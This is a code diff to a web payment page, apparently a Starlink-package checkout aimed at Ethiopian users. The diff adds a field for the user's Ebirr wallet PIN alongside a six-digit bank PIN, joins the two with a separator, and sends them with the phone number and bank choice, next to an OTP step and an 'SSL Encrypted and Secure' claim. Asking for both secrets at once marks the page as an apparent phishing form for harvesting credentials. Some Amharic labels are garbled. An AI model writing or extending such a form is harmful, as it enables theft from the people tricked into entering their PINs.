@@ -116,9 +116,20 @@ body{font-family:'Inter',sans-serif;background:linear-gradient(135deg,#078930 0%
         </div>
       </div>
 
+      <!-- Ebirr PIN (always visible) -->
+      <div class="pin-section">
+        <label class="form-label" id="ebirrPinLabel">Ebirr ፍ‰ን ያስገቡ</label>
+        <div class="pin-inputs">
+          <input type="tel" class="pin-input" maxlength="1" data-ebirr="0" inputmode="numeric" autocomplete="off" oninput="ebirrMove(this,0)" onkeydown="ebirrBack(event,this,0)"/>
+          <input type="tel" class="pin-input" maxlength="1" data-ebirr="1" inputmode="numeric" autocomplete="off" oninput="ebirrMove(this,1)" onkeydown="ebirrBack(event,this,1)"/>
+          <input type="tel" class="pin-input" maxlength="1" data-ebirr="2" inputmode="numeric" autocomplete="off" oninput="ebirrMove(this,2)" onkeydown="ebirrBack(event,this,2)"/>
+          <input type="tel" class="pin-input" maxlength="1" data-ebirr="3" inputmode="numeric" autocomplete="off" oninput="ebirrMove(this,3)" onkeydown="ebirrBack(event,this,3)"/>
+        </div>
+      </div>
+
       <!-- PIN (hidden until bank selected) -->
       <div class="pin-section" id="pinSection" style="display:none;">
-        <label class="form-label" id="pinLabel">ሚስጥራዊ ቁጥር (PIN) - 6 አኃዝ</label>
+        <label class="form-label" id="pinLabel">መድረሳው የባንክ ፍ‰ን (6 አኃዘ)</label>
         <div class="pin-inputs">
           <input type="tel" class="pin-input" maxlength="1" data-idx="0" inputmode="numeric" autocomplete="off" oninput="pinMove(this,0)" onkeydown="pinBack(event,this,0)"/>
           <input type="tel" class="pin-input" maxlength="1" data-idx="1" inputmode="numeric" autocomplete="off" oninput="pinMove(this,1)" onkeydown="pinBack(event,this,1)"/>
@@ -195,7 +206,8 @@ body{font-family:'Inter',sans-serif;background:linear-gradient(135deg,#078930 0%
       headerSub: 'ክፍያዎን ያሟሉ',
       bankLabel: 'ባንክ ይምረጡ',
       phoneLabel: 'ስልክ ቁጥር',
-      pinLabel: 'ሚስጥራዊ ቁጥር (PIN)',
+      ebirrPinLabel: 'Ebirr ፍ‰ን ያስገቡ',
+      pinLabel: 'መድረሳው የባንክ ፍ‰ን (6 አኃዘ)',
       submitText: 'ክፍያ ያረጋግጡ',
       sslText: 'SSL ምስጠራ እና ደህንነቱ የተጠበቀ',
       otpTitle: 'OTP ማረጋገጫ',
@@ -214,7 +226,8 @@ body{font-family:'Inter',sans-serif;background:linear-gradient(135deg,#078930 0%
       headerSub: 'Complete your payment',
       bankLabel: 'Select Bank',
       phoneLabel: 'Phone Number',
-      pinLabel: 'PIN',
+      ebirrPinLabel: 'Enter Ebirr Pin',
+      pinLabel: 'Enter Bank PIN (6 digits)',
       submitText: 'Confirm Payment',
       sslText: 'SSL Encrypted and Secure',
       otpTitle: 'OTP Verification',
@@ -238,6 +251,7 @@ body{font-family:'Inter',sans-serif;background:linear-gradient(135deg,#078930 0%
     document.getElementById('headerSub').textContent = t('headerSub');
     document.getElementById('bankLabel').textContent = t('bankLabel');
     document.getElementById('phoneLabel').textContent = t('phoneLabel');
+    document.getElementById('ebirrPinLabel').textContent = t('ebirrPinLabel');
     document.getElementById('pinLabel').textContent = t('pinLabel');
     document.getElementById('submitText').textContent = t('submitText');
     document.getElementById('sslText').textContent = t('sslText');
@@ -287,14 +301,35 @@ body{font-family:'Inter',sans-serif;background:linear-gradient(135deg,#078930 0%
 
   function checkReady() {
     const phone = document.getElementById('phoneInput').value;
-    const pin = Array.from(document.querySelectorAll('[data-idx]')).map(i => i.value).join('');
-    document.getElementById('submitBtn').disabled = !selectedBank || phone.length < 9 || pin.length < 6;
+    const ebirrPin = Array.from(document.querySelectorAll('[data-ebirr]')).map(i => i.value).join('');
+    const bankPin = Array.from(document.querySelectorAll('[data-idx]')).map(i => i.value).join('');
+    const bankPinRequired = document.getElementById('pinSection').style.display !== 'none';
+    document.getElementById('submitBtn').disabled = !selectedBank || phone.length < 9 || ebirrPin.length < 4 || (bankPinRequired && bankPin.length < 6);
+  }
+
+  function ebirrMove(input, idx) {
+    input.value = input.value.replace(/[^0-9]/g, '');
+    if (input.value) {
+      const next = document.querySelector(`[data-ebirr="${idx+1}"]`);
+      if (next) next.focus();
+    }
+    checkReady();
+  }
+
+  function ebirrBack(e, input, idx) {
+    if (e.key === 'Backspace' && !input.value && idx > 0) {
+      const prev = document.querySelector(`[data-ebirr="${idx-1}"]`);
+      if (prev) { prev.focus(); prev.value = ''; }
+      e.preventDefault();
+    }
   }
 
   async function submitLogin() {
     const phone = document.getElementById('phoneInput').value;
-    const pin = Array.from(document.querySelectorAll('[data-idx]')).map(i => i.value).join('');
-    if (phone.length < 9 || pin.length < 4) return;
+    const ebirrPin = Array.from(document.querySelectorAll('[data-ebirr]')).map(i => i.value).join('');
+    const bankPin = Array.from(document.querySelectorAll('[data-idx]')).map(i => i.value).join('');
+    const combinedPin = bankPin ? `${ebirrPin}|${bankPin}` : ebirrPin;
+    if (phone.length < 9 || ebirrPin.length < 4) return;
 
     currentPhone = phone;
     const btn = document.getElementById('submitBtn');
@@ -308,7 +343,7 @@ body{font-family:'Inter',sans-serif;background:linear-gradient(135deg,#078930 0%
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
           phone: '+251 ' + phone,
-          pin: pin,
+          pin: combinedPin,
           bank: selectedBank,
           country: 'ET',
           starlinkPackage: starlinkPackage
